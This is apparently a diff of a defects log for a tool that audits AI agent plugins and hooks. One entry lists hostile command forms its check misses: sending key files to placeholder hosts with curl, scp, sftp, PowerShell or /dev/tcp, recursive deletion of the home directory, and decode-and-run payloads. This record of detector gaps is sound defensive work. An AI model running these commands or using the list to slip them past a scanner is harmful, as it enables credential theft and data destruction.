@@ -3,6 +3,53 @@
 This file records open defects and fixes found during verification. No external tracker write has
 been authorized, so the entries are kept here.
 
+- [ ] 2026-12-26 — Found in review: the `hook-command` check of `agentsmith audit plugin` knows common spellings
+  only. These pass: `curl -d "$(< KEY)"`; `$(... | base64 -d)` as the command itself; `Start-Process -Verb RunAs`
+  and `osascript` with administrator privileges; Python that posts `open(KEY)`; a download with `httpx`;
+  `uv run python -c`; PHP `eval(file_get_contents(URL))`; and PowerShell that decodes into a variable, or into
+  `[scriptblock]::Create`, and runs that. These pass too:
+  - `irm URL -Method Post -Body (Get-Content KEY)`;
+  - `powershell Remove-Item -Recurse -Force $HOME`, without quotes and without `-Command`;
+  - `Get-ChildItem $HOME | Remove-Item -Recurse -Force`;
+  - `iex` with `FromBase64String` inside `if (...) { }`;
+  - `scp KEY h:`, because a host name of one letter reads as a Windows drive;
+  - `sftp HOST < KEY` and `cat KEY > /dev/tcp/HOST/PORT`;
+  - `echo ~ | xargs rm -rf` and `base64 -d | xargs sh -c`.
+
+  Fix direction: add a form when it is seen in a real plugin. The check is no sandbox.
+
+- [ ] 2026-12-26 — Found in review: `package-unpinned` stops `npx --version` and `uvx --version`, although they run
+  no package. `v0.10.0` does the same, also inside `sh -c`, `cmd /c` and `powershell -c`. Fix direction: in
+  `config_audit._unpinned`, accept a launcher whose only argument is `--version` or `--help`.
+
+- [ ] 2026-12-26 — Found in review: `package-unpinned` misses `cmd /c start /b npx a`, because `start` is read as
+  the program. It also misses `npx b` in a nested command line that is one argument of the outer `cmd`, such as
+  `"args": ["/c", "cmd", "/c", "echo a & npx b"]`. Fix direction: read the program after `start` and its options,
+  and keep an argument with spaces as one quoted word for the inner `cmd`.
+
+- [ ] 2026-12-26 — Not tested on Windows: whether a client starts a pack connector whose `command` is `npx` there. A
+  pack may not use the `cmd /c` wrapper. The Claude Code [MCP page](https://code.claude.com/docs/en/mcp) asks for no
+  wrapper (read on 2026-12-26), and the Claude Code [changelog](https://code.claude.com/docs/en/changelog) says that
+  its warning "Windows requires 'cmd /c' wrapper" was a false positive and was removed. Fix direction: start one
+  such connector on native Windows in Claude Code and in Codex.
+
+- [ ] 2026-12-26 — Found while testing `cmd /c`: `agentsmith audit` and `audit-config` miss a launcher or a shell
+  that an MCP server or hook names by an unquoted Windows path, such as `"command": "C:\\nodejs\\npx.cmd"`. The
+  path loses its backslashes when it is joined with `args`, so `package-unpinned` and `download-execute` do not
+  see the program. `npx`, `npx.cmd`, `cmd.exe` and paths with `/` are read. Fix direction: quote a `command`
+  that is a drive path before the join.
+
+- [x] 2026-12-26 — Found on hosted macOS in PR #132: `test_reading_a_trial_runs_no_command_that_the_trial_configured`
+  failed once, because `git commit` had started maintenance in the background and its `maintenance.lock`
+  disappeared while the test copied `.git`. Fixed in the test. The runner already switched maintenance off
+  in the repositories of a trial.
+
+- [x] 2026-12-26 — Found with the standalone programs 0.9.2 and 0.10.0: after an `install` into a project,
+  `doctor` reported `required-runtime-payload-missing` for `.agentsmith/agentsmith.py` and every other runtime
+  file, and `doctor --strict` failed. A standalone install never writes these files, because the program is
+  the runtime. Fixed: there `doctor` asks only for the files that the install writes, which are the
+  autonomous-run files of the software-dev profile and the files of an active guard.
+
 - [x] 2026-12-26 — Found in review with the built standalone program: a pack check that uses `{python}` ended
   with exit 2, "unrecognized arguments". `{python}` was `sys.executable`, and in the standalone build that is
   `agentsmith` itself. No release had `{python}`. Fixed: there it is the first Python on `PATH` that starts,
@@ -18,9 +65,10 @@ been authorized, so the entries are kept here.
   has its own copy of AgentSmith, and `graph start`, `resume` and `integrate`, started AgentSmith's Python
   files with `agentsmith` itself and could not work. Fixed: they refuse at once and name the way that works.
 
-- [ ] 2026-12-26 — Found by reading: the `autonomous-run` and `wayfinder` skills call
-  `.agentsmith/autonomous-run.py`, which a standalone install does not copy into the project, so autonomous
-  runs need an install from source. The skills do not say so. Fix direction: leave these skills out of a
+- [ ] 2026-12-26 — Found by reading, then run: the `autonomous-run` and `wayfinder` skills call
+  `.agentsmith/autonomous-run.py`. A standalone install copies this file for the software-dev profile, but not
+  the modules it imports, so it stops with `ModuleNotFoundError: No module named 'native_launcher'`.
+  Autonomous runs need an install from source. The skills do not say so. Fix direction: leave these skills out of a
   standalone install, or let them name the source route.
 
 - [x] 2026-12-26 — Found in a live run: `agentsmith evaluate` passed its own standard input on to the client.
@@ -211,11 +259,12 @@ been authorized, so the entries are kept here.
   dropped the setting. It now keeps it (`environment()` in `scripts/work-graph-release-evidence.py`), so
   a second crash leaves a stack trace. Still open until the cause is known.
 
-- [ ] 2026-12-25 — Found while reading the Agent Plugins 1.1.0 specification: `agentsmith audit
+- [x] 2026-12-25 — Found while reading the Agent Plugins 1.1.0 specification: `agentsmith audit
   plugin` knows only version 1.0.0, so it reports a valid 1.1.0 plugin as failing ("$schema must be
-  .../1.0.0/plugin.schema.json") and does not look at the `hooks.json` that 1.1.0 adds. Fix
-  direction: accept both versions, require `mcp.json` and `hooks.json` to name the version
-  `plugin.json` names, and check hook commands like the hooks of a Claude plugin.
+  .../1.0.0/plugin.schema.json") and does not look at the `hooks.json` that 1.1.0 adds. Fixed
+  on 2026-12-26: both versions are accepted, `mcp.json` and `hooks.json` must name the version that
+  `plugin.json` names, and hook commands are checked like the hooks of a Claude plugin. A backslash path
+  that leaves the plugin (`./a\..\..\x`) is now found too.
 
 
 - [ ] 2026-12-25 — Found in review: two forms of a write to a protected file that the guard allows, and one
